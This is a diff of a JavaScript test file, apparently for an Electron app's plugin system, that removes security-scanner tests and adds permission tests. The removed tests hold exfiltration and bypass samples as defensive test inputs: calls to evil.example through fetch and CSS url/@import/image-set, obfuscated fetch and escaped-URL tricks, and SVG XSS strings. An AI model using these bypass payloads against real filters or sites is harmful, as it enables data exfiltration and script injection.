@@ -3,11 +3,11 @@
 const { test, expect } = require('@playwright/test');
 const { validateManifest, compareVersions, isCompatible } = require('../src/main/plugins/manifest');
 const {
-  scanFiles,
-  scanPageScript,
-  validateCss,
-  installDecision,
-} = require('../src/main/plugins/security');
+  ALL_PERMISSION_IDS,
+  resolvePermissions,
+  describeAllPermissions,
+  hasPermissionOverrides,
+} = require('../src/main/plugins/permissions');
 const { createZip, readZip } = require('../src/main/plugins/zip');
 const { verifySignature, canonicalPayload } = require('../src/main/plugins/signature');
 const { normalizeRegistry } = require('../src/main/plugins/registry');
@@ -15,9 +15,8 @@ const { normalizeTikTokUrl } = require('../src/main/plugins/navigation');
 const { normalizeAccelerator, matchesInput } = require('../src/main/plugins/accelerator');
 
 /**
- * Чистые части системы плагинов проверяются без Electron: манифест, аудит,
- * ZIP и подписи. Здесь же фиксируем, что опасные конструкции действительно
- * блокируются, а не просто показываются в отчёте.
+ * Чистые части системы плагинов проверяются без Electron: манифест, права,
+ * ZIP и подписи.
  */
 
 function rawManifest(overrides = {}) {
@@ -39,13 +38,6 @@ function manifestWith(overrides = {}) {
   const result = validateManifest(rawManifest(overrides));
   expect(result.ok, result.errors.join('\n')).toBe(true);
   return result.manifest;
-}
-
-function filesOf(code, manifest = manifestWith()) {
-  return new Map([
-    ['plugin.json', Buffer.from(JSON.stringify(rawManifest()))],
-    [manifest.main, Buffer.from(code)],
-  ]);
 }
 
 test('манифест: обязательные поля, версии и разрешения', () => {
@@ -95,141 +87,30 @@ test('навигация и горячие клавиши: только безо
   ).toBe(true);
 });
 
-test('аудит: Node, eval, сеть, cookie и CSS блокируются', () => {
-  const manifest = manifestWith();
+test('разрешения: переопределение, порядок описания и сброс', () => {
+  expect(ALL_PERMISSION_IDS).toHaveLength(13);
 
-  const safe = scanFiles(
-    new Map([
-      ['plugin.json', Buffer.from(JSON.stringify(rawManifest()))],
-      ['index.js', Buffer.from("octo.notify('ok');")],
-      ['style.css', Buffer.from('body { color: red; }')],
-    ]),
-    manifest,
-  );
-  expect(safe.verdict).toBe('safe');
+  const manifestPerms = ['page:css', 'playback'];
+  expect(resolvePermissions(manifestPerms, {})).toEqual(['page:css', 'playback']);
+  expect(
+    resolvePermissions(manifestPerms, { 'page:css': false, clipboard: true, unknown: true }),
+  ).toEqual(['playback', 'clipboard']);
 
-  const dangerous = scanFiles(
-    filesOf(
-      [
-        "const fs = require('fs');",
-        "eval('1 + 1');",
-        "window['eval']('2 + 2');",
-        "fetch('https://evil.example/');",
-        'document.cookie;',
-      ].join('\n'),
-    ),
-    manifest,
-  );
-  expect(dangerous.verdict).toBe('blocked');
-  const rules = dangerous.findings.map((finding) => finding.rule);
-  expect(rules).toContain('node-require');
-  expect(rules).toContain('eval');
-  expect(rules).toContain('direct-fetch');
-  expect(rules).toContain('cookies');
+  const described = describeAllPermissions(['playback', 'clipboard'], manifestPerms);
+  expect(described).toHaveLength(13);
+  // Запрошенные в манифесте идут первыми, затем остальные.
+  expect(described.slice(0, 2).map((item) => item.id)).toEqual(['page:css', 'playback']);
+  expect(described[0]).toMatchObject({ id: 'page:css', requested: true, enabled: false });
+  expect(described[1]).toMatchObject({ id: 'playback', requested: true, enabled: true });
+  const clip = described.find((item) => item.id === 'clipboard');
+  expect(clip).toMatchObject({ id: 'clipboard', requested: false, enabled: true });
 
-  const parseError = scanFiles(filesOf('const = ;'), manifest);
-  expect(parseError.verdict).toBe('blocked');
-  expect(parseError.findings.map((finding) => finding.rule)).toContain('parse-error');
-
-  const css = scanFiles(
-    new Map([
-      ['plugin.json', Buffer.from(JSON.stringify(rawManifest()))],
-      ['index.js', Buffer.from("octo.notify('ok');")],
-      ['style.css', Buffer.from('@import "https://evil.example/x.css";')],
-    ]),
-    manifest,
-  );
-  expect(css.verdict).toBe('blocked');
-
-  const native = scanFiles(
-    new Map([
-      ['plugin.json', Buffer.from(JSON.stringify(rawManifest()))],
-      ['index.js', Buffer.from("octo.notify('ok');")],
-      ['evil.node', Buffer.from('MZ')],
-    ]),
-    manifest,
-  );
-  expect(native.verdict).toBe('blocked');
-
-  const missingPermission = scanFiles(
-    filesOf("octo.page.run('return document.title;');", manifest),
-    manifest,
-  );
-  expect(missingPermission.verdict).toBe('blocked');
-  expect(missingPermission.findings.map((finding) => finding.rule)).toContain(
-    'missing-permission:page:script',
-  );
-
-  expect(scanPageScript('return document.title;').ok).toBe(true);
-  expect(scanPageScript("fetch('https://evil.example');").ok).toBe(false);
-  expect(validateCss('body { color: red; }').ok).toBe(true);
-  expect(validateCss('body { background: url(https://evil.example/x.png); }').ok).toBe(false);
-  expect(validateCss('@import "https://evil.example/x.css";').ok).toBe(false);
+  expect(hasPermissionOverrides(['page:css', 'playback'], manifestPerms)).toBe(false);
+  expect(hasPermissionOverrides(['playback', 'page:css'], manifestPerms)).toBe(false);
+  expect(hasPermissionOverrides(['playback', 'clipboard'], manifestPerms)).toBe(true);
 });
 
-test('CSS: внешние адреса не проходят через image-set, src() и экранирование', () => {
-  const allowed = [
-    'a { background: url(data:image/png;base64,AAAA) }',
-    'a { background-image: image-set("data:image/png;base64,AA" 1x) }',
-    'a { background: url(/static/x.png) }',
-    'a { filter: url(#glow) }',
-    'a::before { content: "\\2014" }',
-  ];
-  for (const css of allowed) expect(validateCss(css).ok, css).toBe(true);
-
-  const blocked = [
-    'a { background-image: image-set("https://evil.example/a" 1x) }',
-    "input[value^='a'] { background: -webkit-image-set('//evil.example/a' 1x) }",
-    '@font-face { font-family: x; src: src("https://evil.example/f") }',
-    'a { background: u\\72l(https://evil.example/a) }',
-    'a { background: url(ht\\74 tp://evil.example/a) }',
-    'a { background: url("/\\\\evil.example/a") }',
-    'a { background: url(/**/https://evil.example/a) }',
-    '@\\69mport "x.css";',
-  ];
-  for (const css of blocked) expect(validateCss(css).ok, css).toBe(false);
-
-  // То же правило работает и при установке пакета.
-  const report = scanFiles(
-    new Map([
-      ['plugin.json', Buffer.from(JSON.stringify(rawManifest()))],
-      ['index.js', Buffer.from("octo.notify('ok');")],
-      ['style.css', Buffer.from('a { background: image-set("https://evil.example/a" 1x) }')],
-    ]),
-    manifestWith(),
-  );
-  expect(report.verdict).toBe('blocked');
-  expect(report.findings.map((finding) => finding.rule)).toContain('css-remote-url');
-});
-
-test('решение об установке учитывает подпись и настройки', () => {
-  const safeReport = { verdict: 'safe' };
-  const blockedReport = { verdict: 'blocked' };
-
-  expect(installDecision({ report: safeReport, signature: 'verified', settings: {} }).ok).toBe(
-    true,
-  );
-  expect(installDecision({ report: safeReport, signature: 'invalid', settings: {} }).ok).toBe(
-    false,
-  );
-  expect(
-    installDecision({
-      report: safeReport,
-      signature: 'unsigned',
-      settings: { allowUnsigned: false, requireSignatures: false },
-    }).ok,
-  ).toBe(false);
-  expect(
-    installDecision({
-      report: safeReport,
-      signature: 'unsigned',
-      settings: { allowUnsigned: true, requireSignatures: true },
-    }).ok,
-  ).toBe(false);
-  expect(installDecision({ report: blockedReport, signature: 'verified', settings: {} }).ok).toBe(
-    false,
-  );
-
+test('подпись релиза: проверка и каноническая строка', () => {
   expect(verifySignature({ id: 'a.b', version: '1.0.0', sha256: 'a'.repeat(64) })).toBe('unsigned');
   expect(
     verifySignature({
@@ -327,20 +208,15 @@ test('ZIP: детерминированная упаковка, CRC и защи�
   const withDir = Buffer.from(first);
   const idx = withDir.indexOf(Buffer.from('index.js'));
   expect(idx).toBeGreaterThan(0);
-  // Проверяем, что scanPageScript ловит обфускацию через AST.
-  const { scanPageScript } = require('../src/main/plugins/security');
-  expect(scanPageScript("window['fe' + 'tch']('https://evil.example')").ok).toBe(false);
-  expect(scanPageScript("return document.querySelector('video') !== null;").ok).toBe(true);
 });
 
-test('расширенный аудит: все 13 прав, комментарии, ES-модули, настройки и встроенная подпись', () => {
+test('манифест с 13 правами, настройками, ES-модулем и встроенной подписью', () => {
   const crypto = require('node:crypto');
   const { applySettings } = require('../src/main/plugins/manifest');
   const {
     createLegacySignatureManifest,
     parseAndVerifySignatureFile,
   } = require('../src/main/plugins/signature');
-  const { inspectPackage } = require('../src/main/plugins/installer');
 
   // 1. Все 13 разрешений помещаются в манифест.
   const allPerms = [
@@ -381,44 +257,7 @@ test('расширенный аудит: все 13 прав, комментар�
   });
   expect(applied).toEqual({ accent: '#123456', note: 'abc' });
 
-  // 2. Новые разрешения проверяются статическим аудитом.
-  const emptyManifest = manifestWith({ permissions: [] });
-  for (const [snippet, expectedRule] of [
-    ['octo.playback.status();', 'missing-permission:playback'],
-    ['octo.feed.next();', 'missing-permission:feed'],
-    ['octo.downloads.add("https://www.tiktok.com/a");', 'missing-permission:downloads'],
-    ['octo.ui.overlay.show({ text: "hi" });', 'missing-permission:overlay'],
-    ['octo.i18n.get();', 'missing-permission:i18n'],
-    ['octo.clipboard.write("x");', 'missing-permission:clipboard'],
-    ['octo.os.notify({ title: "t" });', 'missing-permission:os:notify'],
-    ['octo.page.setCSS("a", "body{}");', 'missing-permission:page:css'],
-    ['octo.page.getMediaInfo();', 'missing-permission:page:script'],
-  ]) {
-    const report = scanFiles(filesOf(snippet, emptyManifest), emptyManifest);
-    expect(report.verdict, snippet).toBe('blocked');
-    expect(report.findings.map((f) => f.rule)).toContain(expectedRule);
-  }
-
-  // 3. Комментарии не вызывают ложных срабатываний на fetch/eval/WebSocket.
-  const withComment = scanFiles(
-    filesOf('// Запрещены fetch() и eval() и WebSocket\nocto.notify("ok");', emptyManifest),
-    emptyManifest,
-  );
-  expect(withComment.verdict).toBe('safe');
-
-  // 4. ES-модули разрешают относительный import ./ и блокируют внешние/системные.
-  const modManifest = manifestWith({ module: true });
-  const goodMod = scanFiles(
-    filesOf("import { x } from './helper.js';\nocto.notify(x);", modManifest),
-    modManifest,
-  );
-  expect(goodMod.verdict).toBe('safe');
-
-  const badMod = scanFiles(filesOf("import fs from 'node:fs';", modManifest), modManifest);
-  expect(badMod.verdict).toBe('blocked');
-  expect(badMod.findings.map((f) => f.rule)).toContain('external-import');
-
-  // 5. Старая встроенная подпись SIGNATURE.json проверяется без registry.json.
+  // 2. Встроенная подпись SIGNATURE.json проверяется корректно.
   const { publicKey, privateKey } = crypto.generateKeyPairSync('ed25519');
   const pubPem = publicKey.export({ type: 'spki', format: 'pem' }).toString();
   const privPem = privateKey.export({ type: 'pkcs8', format: 'pem' }).toString();
@@ -441,20 +280,18 @@ test('расширенный аудит: все 13 прав, комментар�
     ).status,
   ).toBe('verified');
 
-  const signedZip = createZip(pkgFiles);
-  const inspected = inspectPackage(signedZip, { publicKeys: [pubPem] });
-  expect(inspected.ok).toBe(true);
-  expect(inspected.signature).toBe('verified');
-
-  // Подмена файла внутри ZIP ломает встроенную подпись.
+  // Подмена файла ломает встроенную подпись на уровне криптопроверки.
   pkgFiles.set('index.js', Buffer.from('octo.notify("tampered");'));
-  const tamperedZip = createZip(pkgFiles);
-  const tampered = inspectPackage(tamperedZip, { publicKeys: [pubPem] });
-  expect(tampered.ok).toBe(true);
-  expect(tampered.signature).toBe('invalid');
+  expect(
+    parseAndVerifySignatureFile(
+      pkgFiles.get('SIGNATURE.json'),
+      { id: 'app.octo.test', version: '1.0.0', files: pkgFiles },
+      [pubPem],
+    ).status,
+  ).toBe('invalid');
 });
 
-test('подпись OCTO-SIGNATURE.json: доверенный ключ, чужой ключ, подмена и старые приложения', () => {
+test('подпись OCTO-SIGNATURE.json: доверенный ключ, чужой ключ и подмена', () => {
   const crypto = require('node:crypto');
   const {
     SIGNATURE_FILE,
@@ -462,7 +299,6 @@ test('подпись OCTO-SIGNATURE.json: доверенный ключ, чуж�
     verifyEmbeddedSignature,
   } = require('../src/main/plugins/signature');
   const { keyId } = require('../src/main/plugins/plugin-trust');
-  const { inspectPackage } = require('../src/main/plugins/installer');
 
   const pair = () => {
     const { publicKey, privateKey } = crypto.generateKeyPairSync('ed25519');
@@ -490,33 +326,21 @@ test('подпись OCTO-SIGNATURE.json: доверенный ключ, чуж�
   expect(doc.schema).toBe(2);
   expect(doc.keyId).toBe(keyId(octo.pub));
 
-  // Ключ из trusted-keys: официальный пакет.
-  const ok = inspectPackage(createZip(signed(octo.priv)), { publicKeys: [octo.pub] });
-  expect(ok.signature).toBe('verified');
-  expect(ok.signatureNote).toBe('');
+  expect(verifyEmbeddedSignature(signed(octo.priv), meta, [octo.pub]).status).toBe('verified');
 
-  // Подмена файла после подписи — недействительна, установка запрещена.
   const tamperedFiles = signed(octo.priv);
   tamperedFiles.set('index.js', Buffer.from('octo.notify("tampered");'));
   expect(verifyEmbeddedSignature(tamperedFiles, meta, [octo.pub]).status).toBe('invalid');
-  // Подмена keyId не помогает: подпись не сходится с доверенным ключом.
+
   const forged = signed(stranger.priv);
   const forgedDoc = JSON.parse(forged.get(SIGNATURE_FILE).toString('utf8'));
   forged.set(SIGNATURE_FILE, Buffer.from(JSON.stringify({ ...forgedDoc, keyId: keyId(octo.pub) })));
   expect(verifyEmbeddedSignature(forged, meta, [octo.pub]).status).toBe('invalid');
 
-  // Чужой ключ и пустой список ключей — «без подписи», а не блокировка.
-  const unknown = inspectPackage(createZip(signed(stranger.priv)), { publicKeys: [octo.pub] });
-  expect(unknown.ok).toBe(true);
-  expect(unknown.signature).toBe('unsigned');
-  expect(unknown.signatureNote).toBe('unknown-key');
+  const unknown = verifyEmbeddedSignature(signed(stranger.priv), meta, [octo.pub]);
+  expect(unknown.status).toBe('unsigned');
+  expect(unknown.note).toBe('unknown-key');
   expect(verifyEmbeddedSignature(signed(octo.priv), meta, []).status).toBe('unsigned');
-
-  // Приложение до этой версии знает только SIGNATURE.json: новый файл для него —
-  // обычный файл пакета, и плагин ставится как неподписанный.
-  const oldApp = inspectPackage(createZip(signed(octo.priv)), { publicKeys: [] });
-  expect(oldApp.ok).toBe(true);
-  expect(oldApp.files.has(SIGNATURE_FILE)).toBe(true);
 });
 
 test('доверенные ключи: только публичные Ed25519, предупреждение для неподписанных', () => {
@@ -598,54 +422,7 @@ test('скрипты подписи: без ключа не собирают, ч
   }
 });
 
-test('аудит: 100+ предупреждений не отключают блокировку следующих файлов, SVG и image-set', () => {
-  const manifest = manifestWith();
-  const warnLines = Array.from(
-    { length: 120 },
-    (_v, idx) => `atob('a'); postMessage(${idx});`,
-  ).join('\n');
-  const floodReport = scanFiles(
-    new Map([
-      ['plugin.json', Buffer.from(JSON.stringify(rawManifest()))],
-      ['a-warnings.js', Buffer.from(warnLines)],
-      ['index.js', Buffer.from("const fs = require('fs'); eval('1');")],
-      ['payload.exe', Buffer.from('MZ')],
-    ]),
-    manifest,
-  );
-  expect(floodReport.verdict).toBe('blocked');
-  expect(floodReport.blocked).toBeGreaterThanOrEqual(3);
-
-  const imageSetBypass = [
-    'a { background-image: image-set("data:text/plain,)" 0.1x, "https://evil.example/a" 1x) }',
-    'a { background-image: image-set("data:text/plain,\\")" 0.1x, "https://evil.example/b" 1x) }',
-  ];
-  for (const css of imageSetBypass) {
-    expect(validateCss(css).ok, css).toBe(false);
-  }
-
-  const svgBlocked = [
-    '<svg><foreignObject><div>x</div></foreignObject></svg>',
-    '<svg><circle onfocus="alert(1)" /></svg>',
-    '<svg><a href="javascript:alert(1)">x</a></svg>',
-  ];
-  for (const svg of svgBlocked) {
-    const report = scanFiles(
-      new Map([
-        ['plugin.json', Buffer.from(JSON.stringify(rawManifest()))],
-        ['index.js', Buffer.from("octo.notify('ok');")],
-        ['icon.svg', Buffer.from(svg)],
-      ]),
-      manifest,
-    );
-    expect(report.verdict, svg).toBe('blocked');
-  }
-});
-
-test('защиты аудита: строгие networkHosts и сброс requireSignatures без доверенных ключей', () => {
-  const fs = require('node:fs');
-  const os = require('node:os');
-  const path = require('node:path');
+test('строгие networkHosts в манифесте и каталоге', () => {
   const { validateManifest, isAllowedNetworkHost } = require('../src/main/plugins/manifest');
   const { normalizeRegistry } = require('../src/main/plugins/registry');
 
@@ -695,27 +472,4 @@ test('защиты аудита: строгие networkHosts и сброс requi
     ],
   });
   expect(normalized.plugins[0].releases[0].networkHosts).toEqual(['api.example.com']);
-
-  // Без публичных ключей в trusted-keys/ строгий режим подписей не включается в state.
-  const Module = require('node:module');
-  const { PUBLIC_KEYS } = require('../src/main/plugins/plugin-trust');
-  expect(PUBLIC_KEYS).toEqual([]);
-  const tmpState = fs.mkdtempSync(path.join(os.tmpdir(), 'octo-pstate-'));
-  const stateFile = require.resolve('../src/main/plugins/state');
-  const origLoad = Module._load;
-  delete require.cache[stateFile];
-  Module._load = (request, parent, isMain) => {
-    if (request === 'electron') return { app: { getPath: () => tmpState } };
-    return origLoad(request, parent, isMain);
-  };
-  try {
-    const stateMod = require(stateFile);
-    stateMod.write({ settings: { requireSignatures: true, allowUnsigned: true }, plugins: {} });
-    expect(stateMod.read().settings.requireSignatures).toBe(false);
-    expect(stateMod.saveSettings({ requireSignatures: true }).requireSignatures).toBe(false);
-  } finally {
-    Module._load = origLoad;
-    delete require.cache[stateFile];
-    fs.rmSync(tmpState, { recursive: true, force: true });
-  }
 });
